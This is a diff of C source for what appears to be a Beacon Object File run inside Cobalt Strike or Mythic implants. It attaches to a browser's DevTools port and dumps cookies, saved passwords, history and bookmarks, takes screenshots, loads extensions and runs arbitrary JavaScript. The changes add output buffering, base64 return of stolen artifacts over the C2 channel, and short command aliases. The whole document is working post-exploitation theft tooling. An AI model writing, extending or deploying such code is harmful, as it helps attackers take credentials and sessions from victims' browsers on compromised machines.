@@ -3,6 +3,7 @@
 #include <winhttp.h>
 #include <wincrypt.h>
 #include <stdint.h>
+#include <stdarg.h>
 
 #ifdef BOF
 #include "beacon.h"
@@ -23,6 +24,7 @@ DECLSPEC_IMPORT LPVOID WINAPI KERNEL32$HeapReAlloc(HANDLE, DWORD, LPVOID, SIZE_T
 DECLSPEC_IMPORT BOOL WINAPI KERNEL32$HeapFree(HANDLE, DWORD, LPVOID);
 DECLSPEC_IMPORT VOID WINAPI KERNEL32$Sleep(DWORD);
 DECLSPEC_IMPORT DWORD WINAPI KERNEL32$GetLastError(void);
+DECLSPEC_IMPORT int __cdecl MSVCRT$vsnprintf(char*, size_t, const char*, va_list);
 
 DECLSPEC_IMPORT HINTERNET WINAPI WINHTTP$WinHttpOpen(LPCWSTR, DWORD, LPCWSTR, LPCWSTR, DWORD);
 DECLSPEC_IMPORT HINTERNET WINAPI WINHTTP$WinHttpConnect(HINTERNET, LPCWSTR, INTERNET_PORT, DWORD);
@@ -45,7 +47,9 @@ DECLSPEC_IMPORT DWORD WINAPI WINHTTP$WinHttpWebSocketClose(HINTERNET, USHORT, PV
 
 DECLSPEC_IMPORT BOOL WINAPI CRYPT32$CryptStringToBinaryA(LPCSTR, DWORD, DWORD, BYTE*, DWORD*,
                                                          DWORD*, DWORD*);
+#ifndef MYTHIC_COFF
 DECLSPEC_IMPORT BOOL BeaconDownload(const char*, const char*, unsigned int);
+#endif
 #else
 #define KERNEL32$GetProcessHeap GetProcessHeap
 #define KERNEL32$HeapAlloc HeapAlloc
@@ -169,6 +173,72 @@ static void h_free(void* p) {
   if (p) KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, p);
 }
 
+#ifdef BOF
+#define INTERNAL_PRINTF_BUFSIZE 8192u
+
+static char* internal_output __attribute__((section(".data"))) = 0;
+static DWORD internal_output_size __attribute__((section(".data"))) = 0;
+
+static int bofstart(void) {
+  internal_output = (char*)h_alloc(INTERNAL_PRINTF_BUFSIZE);
+  internal_output_size = 0;
+  return internal_output != 0;
+}
+
+static void printoutput(BOOL done) {
+  if (internal_output && internal_output_size) {
+    BeaconOutput(CALLBACK_OUTPUT_UTF8, internal_output, (int)internal_output_size);
+    internal_output_size = 0;
+    bytes_zero(internal_output, INTERNAL_PRINTF_BUFSIZE);
+  }
+  if (done && internal_output) {
+    h_free(internal_output);
+    internal_output = 0;
+  }
+}
+
+static void internal_printf(const char* format, ...) {
+  va_list args;
+  int needed;
+  char* formatted;
+  SIZE_T offset = 0;
+
+  if (!internal_output || !format) return;
+  va_start(args, format);
+  needed = MSVCRT$vsnprintf(0, 0, format, args);
+  va_end(args);
+  if (needed <= 0) return;
+
+  formatted = (char*)h_alloc((SIZE_T)needed + 1u);
+  if (!formatted) return;
+  va_start(args, format);
+  MSVCRT$vsnprintf(formatted, (SIZE_T)needed + 1u, format, args);
+  va_end(args);
+
+  while (offset < (SIZE_T)needed) {
+    SIZE_T available = INTERNAL_PRINTF_BUFSIZE - internal_output_size;
+    SIZE_T remaining = (SIZE_T)needed - offset;
+    SIZE_T transfer = remaining < available ? remaining : available;
+    bytes_copy(internal_output + internal_output_size, formatted + offset, transfer);
+    internal_output_size += (DWORD)transfer;
+    offset += transfer;
+    if (internal_output_size == INTERNAL_PRINTF_BUFSIZE) printoutput(FALSE);
+  }
+  h_free(formatted);
+}
+
+static int output_begin(void) {
+  if (bofstart()) return 1;
+  {
+    static const char message[] = "[-] Failed to initialize the output buffer\n";
+    BeaconOutput(CALLBACK_ERROR, (char*)message, sizeof(message) - 1);
+  }
+  return 0;
+}
+
+#define BeaconPrintf(type, format, ...) internal_printf(format "\n", ##__VA_ARGS__)
+#endif
+
 static int buf_reserve(BUF* b, DWORD extra, DWORD max) {
   if (extra > max || b->len > max - extra) return 0;
   DWORD need = b->len + extra + 1;
@@ -233,6 +303,7 @@ static void buf_free(BUF* b) {
 static void out_text(const char* text) {
   if (!text) return;
 #ifdef BOF
+  printoutput(FALSE);
   BeaconOutput(CALLBACK_OUTPUT_UTF8, (char*)text, (int)s_len(text));
 #else
   printf("%s\n", text);
@@ -257,12 +328,58 @@ static void out_status(const char* text) {
 
 static int out_artifact(const char* name, const BYTE* data, DWORD len) {
 #ifdef BOF
+#ifdef MYTHIC_COFF
+  DWORD i;
+  int is_text = 1;
+  for (i = 0; i < len; i++) {
+    BYTE c = data[i];
+    if (c == 0 || (c < 0x20 && c != '\r' && c != '\n' && c != '\t')) {
+      is_text = 0;
+      break;
+    }
+  }
+  BeaconPrintf(CALLBACK_OUTPUT, "[+] %s (%lu bytes)", name, len);
+  if (is_text) {
+    printoutput(FALSE);
+    BeaconOutput(CALLBACK_OUTPUT_UTF8, (char*)data, (int)len);
+    return 1;
+  }
+
+  static const char alphabet[] =
+      "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+  SIZE_T encoded_len = ((SIZE_T)len + 2u) / 3u * 4u;
+  char* encoded = (char*)h_alloc(encoded_len + 1u);
+  if (!encoded) {
+    BeaconPrintf(CALLBACK_ERROR, "[-] Could not encode binary output for %s", name);
+    return 0;
+  }
+  SIZE_T in_pos = 0;
+  SIZE_T out_pos = 0;
+  while (in_pos < len) {
+    DWORD remaining = len - (DWORD)in_pos;
+    uint32_t a = data[in_pos++];
+    uint32_t b = remaining > 1 ? data[in_pos++] : 0;
+    uint32_t c = remaining > 2 ? data[in_pos++] : 0;
+    uint32_t triple = (a << 16) | (b << 8) | c;
+    encoded[out_pos++] = alphabet[(triple >> 18) & 0x3f];
+    encoded[out_pos++] = alphabet[(triple >> 12) & 0x3f];
+    encoded[out_pos++] = remaining > 1 ? alphabet[(triple >> 6) & 0x3f] : '=';
+    encoded[out_pos++] = remaining > 2 ? alphabet[triple & 0x3f] : '=';
+  }
+  encoded[out_pos] = 0;
+  BeaconPrintf(CALLBACK_OUTPUT, "[*] Binary output is base64 encoded");
+  printoutput(FALSE);
+  BeaconOutput(CALLBACK_OUTPUT_UTF8, encoded, (int)out_pos);
+  h_free(encoded);
+  return 1;
+#else
   if (!BeaconDownload(name, (const char*)data, len)) {
     BeaconPrintf(CALLBACK_ERROR, "[-] BeaconDownload failed for %s", name);
     return 0;
   }
   BeaconPrintf(CALLBACK_OUTPUT, "[+] Downloaded %s (%lu bytes)", name, len);
   return 1;
+#endif
 #else
   FILE* f = fopen(name, "wb");
   if (!f) return 0;
@@ -1009,34 +1126,228 @@ static void copy_arg(char* dst, DWORD cap, char* src, int len) {
   dst[n] = 0;
 }
 
-void go(char* args, int alen) {
+static int parse_port_arg(datap* parser) {
+  int port = BeaconDataInt(parser);
+  return port > 0 ? port : 9222;
+}
+
+static void parse_string_arg(datap* parser, char* dst, DWORD cap) {
+  int len = 0;
+  char* value = BeaconDataExtract(parser, &len);
+  copy_arg(dst, cap, value, len);
+}
+
+static void run_eval_blob(INTERNET_PORT port, const char* target, char* expression,
+                          int expression_len) {
+  char* eval_expression = 0;
+  char* eval_copy = 0;
+  if (!expression || expression_len < 1) {
+    out_error("eval requires a JavaScript expression");
+    return;
+  }
+  DWORD payload_len = (DWORD)expression_len;
+  if (expression[expression_len - 1] == 0) payload_len--;
+  if (payload_len > CDPTK_MAX_EVAL) {
+    out_error("eval expression exceeds 65535 bytes");
+    return;
+  }
+  if (expression[expression_len - 1] == 0) {
+    eval_expression = expression;
+  } else {
+    eval_copy = (char*)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), 0,
+                                          (SIZE_T)payload_len + 1);
+    if (!eval_copy) {
+      out_error("unable to allocate the JavaScript expression");
+      return;
+    }
+    bytes_copy(eval_copy, expression, payload_len);
+    eval_copy[payload_len] = 0;
+    eval_expression = eval_copy;
+  }
+  dispatch("eval", port, target, eval_expression, 0);
+  if (eval_copy) KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, eval_copy);
+}
+
+void go_discover(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; BeaconDataParse(&parser, args, alen);
+  dispatch("discover", (INTERNET_PORT)parse_port_arg(&parser), "", "", 0);
+  printoutput(TRUE);
+}
+
+void disc(char* args, int alen) { go_discover(args, alen); }
+
+void go_tabs(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; BeaconDataParse(&parser, args, alen);
+  dispatch("tabs", (INTERNET_PORT)parse_port_arg(&parser), "", "", 0);
+  printoutput(TRUE);
+}
+
+void tabs(char* args, int alen) { go_tabs(args, alen); }
+
+void go_cookies(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char host[512] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, host, sizeof(host));
+  dispatch("cookies", (INTERNET_PORT)port, host, "", 0);
+  printoutput(TRUE);
+}
+
+void cookie(char* args, int alen) { go_cookies(args, alen); }
+
+void go_page_new(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char url[4096] = {0}, mode[32] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, url, sizeof(url));
+  parse_string_arg(&parser, mode, sizeof(mode));
+  dispatch("page-new", (INTERNET_PORT)port, url, mode, 0);
+  printoutput(TRUE);
+}
+
+void pgnew(char* args, int alen) { go_page_new(args, alen); }
+
+void go_page_close(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char target[128] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, target, sizeof(target));
+  dispatch("page-close", (INTERNET_PORT)port, target, "", 0);
+  printoutput(TRUE);
+}
+
+void pgclose(char* args, int alen) { go_page_close(args, alen); }
+
+void go_contexts(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; BeaconDataParse(&parser, args, alen);
+  dispatch("contexts", (INTERNET_PORT)parse_port_arg(&parser), "", "", 0);
+  printoutput(TRUE);
+}
+
+void ctxs(char* args, int alen) { go_contexts(args, alen); }
+
+void go_context_dispose(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char context[128] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, context, sizeof(context));
+  dispatch("context-dispose", (INTERNET_PORT)port, context, "", 0);
+  printoutput(TRUE);
+}
+
+void ctxdel(char* args, int alen) { go_context_dispose(args, alen); }
+
+void go_screenshot(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char target[512] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, target, sizeof(target));
+  int full_page = BeaconDataInt(&parser);
+  dispatch("screenshot", (INTERNET_PORT)port, target, "", full_page ? 1 : 0);
+  printoutput(TRUE);
+}
+
+void screen(char* args, int alen) { go_screenshot(args, alen); }
+
+void go_snapshot(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char target[512] = {0}, kind[16] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, target, sizeof(target));
+  parse_string_arg(&parser, kind, sizeof(kind));
+  dispatch("snapshot", (INTERNET_PORT)port, target, kind, 0);
+  printoutput(TRUE);
+}
+
+void snap(char* args, int alen) { go_snapshot(args, alen); }
+
+void go_extensions_load(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char path[4096] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, path, sizeof(path));
+  int incognito = BeaconDataInt(&parser);
+  dispatch("extensions-load", (INTERNET_PORT)port, path, "", incognito ? 1 : 0);
+  printoutput(TRUE);
+}
+
+void extload(char* args, int alen) { go_extensions_load(args, alen); }
+
+void go_bookmarks(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; BeaconDataParse(&parser, args, alen);
+  dispatch("bookmarks", (INTERNET_PORT)parse_port_arg(&parser), "", "", 0);
+  printoutput(TRUE);
+}
+
+void bmarks(char* args, int alen) { go_bookmarks(args, alen); }
+
+void go_history(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char query[1024] = {0}; BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, query, sizeof(query));
+  dispatch("history", (INTERNET_PORT)port, query, "", 0);
+  printoutput(TRUE);
+}
+
+void hist(char* args, int alen) { go_history(args, alen); }
+
+void go_saved_passwords(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; BeaconDataParse(&parser, args, alen);
+  dispatch("saved-passwords", (INTERNET_PORT)parse_port_arg(&parser), "", "", 0);
+  printoutput(TRUE);
+}
+
+void savpwd(char* args, int alen) { go_saved_passwords(args, alen); }
+
+void go_extensions(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; BeaconDataParse(&parser, args, alen);
+  dispatch("extensions", (INTERNET_PORT)parse_port_arg(&parser), "", "", 0);
+  printoutput(TRUE);
+}
+
+void exts(char* args, int alen) { go_extensions(args, alen); }
+
+void go_eval_file(char* args, int alen) {
+  if (!output_begin()) return;
+  datap parser; char target[128] = {0}; int expression_len = 0;
+  BeaconDataParse(&parser, args, alen);
+  int port = parse_port_arg(&parser); parse_string_arg(&parser, target, sizeof(target));
+  char* expression = BeaconDataExtract(&parser, &expression_len);
+  run_eval_blob((INTERNET_PORT)port, target, expression, expression_len);
+  printoutput(TRUE);
+}
+
+void eval(char* args, int alen) { go_eval_file(args, alen); }
+
+static void go_generic(char* args, int alen) {
+  if (!output_begin()) return;
   datap parser;
   int n = 0, arg2_len = 0;
   char command[64] = {0}, arg1[4096] = {0}, arg2[256] = {0};
-  char* eval_expression = 0;
   BeaconDataParse(&parser, args, alen);
   char* p = BeaconDataExtract(&parser, &n); copy_arg(command, sizeof(command), p, n);
   int port = BeaconDataInt(&parser);
   p = BeaconDataExtract(&parser, &n); copy_arg(arg1, sizeof(arg1), p, n);
   p = BeaconDataExtract(&parser, &arg2_len);
   if (s_eq(command, "eval")) {
-    if (!p || arg2_len < 2 || p[arg2_len - 1] != 0) {
-      out_error("eval requires a null-terminated JavaScript expression");
+    BeaconDataInt(&parser);
+    if (!command[0]) {
+      out_error("command required");
+      printoutput(TRUE);
       return;
     }
-    if ((unsigned int)(arg2_len - 1) > CDPTK_MAX_EVAL) {
-      out_error("eval expression exceeds 65535 bytes");
-      return;
-    }
-    eval_expression = p;
+    run_eval_blob((INTERNET_PORT)port, arg1, p, arg2_len);
+    printoutput(TRUE);
+    return;
   } else {
     copy_arg(arg2, sizeof(arg2), p, arg2_len);
   }
   int flags = BeaconDataInt(&parser);
-  if (!command[0]) { out_error("command required"); return; }
-  dispatch(command, (INTERNET_PORT)port, arg1,
-           eval_expression ? eval_expression : arg2, flags);
+  if (!command[0]) { out_error("command required"); printoutput(TRUE); return; }
+  dispatch(command, (INTERNET_PORT)port, arg1, arg2, flags);
+  printoutput(TRUE);
 }
+
+void go(char* args, int alen) { go_generic(args, alen); }
 #else
 int main(int argc, char** argv) {
   if (argc < 2) {
